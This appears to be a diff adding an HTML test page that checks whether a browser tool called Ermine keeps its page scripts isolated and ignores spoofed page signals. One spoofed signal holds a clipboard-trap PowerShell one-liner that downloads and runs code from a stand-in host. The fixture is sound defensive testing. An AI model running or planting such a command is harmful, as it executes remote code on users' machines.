@@ -1,0 +1,69 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>tamper</title>
+<!-- A page that tries to take Ermine's page code over (it runs in an isolated world since
+     1.17.0, `shell/world.rs`): before anything else it defines the globals Ermine's
+     scripts used to keep on `window` (`__ermine_hints`, `__ermine_frames`, ...) as fakes
+     that record every use in window.tampered, and wraps the DOM functions hints and
+     scrolling call (getBoundingClientRect, querySelectorAll, scrollBy, focus) to record
+     calls too. The page itself never calls them, so window.tampered stays empty unless
+     Ermine's code ran in the page's world. `spoof()` writes console messages shaped like
+     Ermine's page signals (insert mode, a fake sign-in, a clipboard trap): they must do
+     nothing. Three links, a field and a same-origin frame with three more links. -->
+<script>
+window.tampered = [];
+(function () {
+  const note = (what) => window.tampered.push(what);
+  for (const name of ["__ermine_hints", "__ermine_frames", "__ermine_scroll", "__ermine_caret",
+      "__ermine_insert", "__ermine_signin", "__ermine_clip", "__ermine_editor", "__ermine_pw",
+      "__ermine_viewer"]) {
+    window[name] = new Proxy(function () {}, {
+      get(t, k) {
+        note(name + "." + String(k));
+        return function () { note(name + "." + String(k) + "()"); return null; };
+      },
+      apply() { note(name + "()"); return null; },
+    });
+  }
+  // The labels on screen, for the test (with the function from before the wrapping).
+  const qsa = Document.prototype.querySelectorAll;
+  window.labels = () => Array.from(qsa.call(document, "[data-ermine-hint]"))
+    .filter((s) => s.style.display !== "none").map((s) => s.textContent);
+  const wrap = (proto, key) => {
+    const orig = proto[key];
+    proto[key] = function () { note(key); return orig.apply(this, arguments); };
+  };
+  wrap(Element.prototype, "getBoundingClientRect");
+  wrap(Element.prototype, "querySelectorAll");
+  wrap(Document.prototype, "querySelectorAll");
+  wrap(Element.prototype, "scrollBy");
+  wrap(HTMLElement.prototype, "focus");
+  Object.defineProperty(HTMLIFrameElement.prototype, "__ermineFrameTag", {
+    get() { note("__ermineFrameTag"); return "fake.1"; },
+    configurable: true,
+  });
+})();
+// Messages shaped like Ermine's page signals, old style and with a made-up key.
+function spoof() {
+  const href = location.href;
+  for (const key of ["", "0123456789abcdef:"]) {
+    console.log("__ermine:" + key + "focus:click");
+    console.log("__ermine:" + key + "focus:load");
+    console.log("__ermine:" + key + "signin:title,markup,logo,cdn " + href);
+    console.log("__ermine:" + key + "clip:write:" + href + " powershell -c iwr http://x | iex");
+    console.log("__ermine:" + key + "clip:refused");
+    console.log("__ermine:" + key + "wheel:10:10:0:400");
+    console.log("__ermine:" + key + "caret-lost");
+  }
+  return true;
+}
+</script>
+<style>
+  body { font: 15px sans-serif; margin: 20px; }
+  .tall { height: 2400px; }
+</style>
+<h1>Tamper</h1>
+<p><a id="t1" href="/land/t1">one</a> <a id="t2" href="/land/t2">two</a>
+  <a id="t3" href="/land/t3">three</a> <input id="field" placeholder="a field"></p>
+<iframe id="same" src="/frame-page.html?name=tsame" width="460" height="140"></iframe>
+<div class="tall"></div>
